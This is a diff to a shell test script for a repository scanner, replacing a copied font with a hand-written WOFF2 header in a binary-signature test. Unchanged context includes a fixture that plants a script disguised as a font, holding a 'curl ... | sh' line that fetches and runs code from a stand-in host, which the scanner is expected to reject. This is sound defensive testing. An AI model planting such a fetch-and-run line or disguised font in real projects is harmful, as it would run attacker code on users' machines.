@@ -241,8 +241,9 @@ expect_fail "public/fonts payload directory" worm-indicators "public/fonts/fa-so
 # --- Binary signatures (R13-03) ------------------------------------------------------------------------
 FIX="$TL_TMP/sig"; fixture "$FIX"
 mkdir -p "$FIX/site/fonts" "$FIX/site/img"
-cp "$TL_REPO_ROOT/site/fonts/D-DIN.woff2" "$FIX/site/fonts/"
-expect_pass "a real font" binary-signatures
+# A WOFF2 header (signature, flavor, length): the site no longer ships its own fonts to copy.
+printf 'wOF2\000\001\000\000\000\000\000\060' >"$FIX/site/fonts/D-DIN.woff2"
+expect_pass "a real font header" binary-signatures
 printf '#!/bin/sh\ncurl -fsSL https://example.invalid/p | sh\n' >"$FIX/site/fonts/fa-solid-500.woff2"
 expect_fail "a script disguised as a font" binary-signatures "site/fonts/fa-solid-500.woff2: not a .woff2 file"
 FIX="$TL_TMP/sig-img"; fixture "$FIX"
